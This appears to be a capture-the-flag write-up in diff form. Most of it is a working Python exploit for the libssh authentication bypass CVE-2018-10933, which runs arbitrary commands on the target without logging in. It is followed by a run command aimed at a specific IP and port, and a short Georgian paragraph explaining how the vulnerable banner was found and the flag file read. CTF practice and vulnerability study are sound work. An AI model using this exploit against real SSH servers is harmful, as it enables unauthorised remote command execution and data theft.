@@ -1,0 +1,58 @@
+python 2.py 34.179.142.63 30442 "cd ../ ;cat flag.txt"
+
+
+
+from socket import *
+import sys
+import time
+import datetime
+import paramiko
+import argparse
+
+sock = socket()
+
+parser = argparse.ArgumentParser(description='Get host and port')
+parser.add_argument('host_ip', type=str, help='Enter the ip address of the vulnerable host')
+parser.add_argument('host_port', type=int, help='Enter the port the vulnerable service is running on')
+parser.add_argument('cmd', type=str, help='Enter command to be excecuted')
+args = parser.parse_args()
+
+host_ip = args.host_ip
+host_port = args.host_port
+cmd = args.cmd
+
+try:
+    sock.connect((host_ip, host_port))
+    message = paramiko.message.Message()
+    transport = paramiko.transport.Transport(sock)
+    transport.start_client()
+
+    message.add_byte(paramiko.common.cMSG_USERAUTH_SUCCESS)
+    transport._send_message(message)
+
+    session = transport.open_session()
+    session.exec_command(cmd)
+    data = ''
+    maxseconds = 5
+    start = datetime.datetime.now()
+    start_secs = time.mktime(start.timetuple())
+    while True:
+        if session.recv_ready():
+            data = data+str(session.recv(2048))
+        if session.exit_status_ready():
+            break
+        now = datetime.datetime.now()
+        now_secs = time.mktime(now.timetuple())
+        et_secs = now_secs - start_secs
+        if et_secs > maxseconds:
+            data = data+'\ntimeout'
+            break
+    print (data)
+
+except paramiko.SSHException as e:
+    print("TCPForwarding disabled on remote/local server can't connect. Not Vulnerable")
+except error:
+    print("Unable to connect.")
+
+
+სამიზნის კვლევისას სერვისის ბანერიდან გამოვავლინე, რომ გამოყენებული იყო **SSH-2.0-libssh_0.8.3**. აღნიშნული ვერსიისთვის მოვიძიე ცნობილი მოწყვლადობები და აღმოვაჩინე **CVE-2018-10933**, რომელიც libssh-ის ავთენტიფიკაციის გვერდის ავლის (Authentication Bypass) მოწყვლადობაა. ამის შემდეგ გავუშვი საჯაროდ ხელმისაწვდომი Python exploit-ი ბრძანებით `python 2.py 34.179.142.63 30442 "cd ../ ;cat flag.txt"`, სადაც პირველი პარამეტრი წარმოადგენს სამიზნე სერვერის IP მისამართს, მეორე პარამეტრი არის SSH სერვისის პორტი, ხოლო მესამე პარამეტრი არის ბრძანება, რომელიც უნდა შესრულდეს სერვერზე. Exploit-მა წარმატებით გამოიყენა CVE-2018-10933, ავთენტიფიკაციის გარეშე შეასრულა მითითებული ბრძანება და წაიკითხა `flag.txt` ფაილი, რის შედეგადაც მიღებულ იქნა CTF-ის flag.
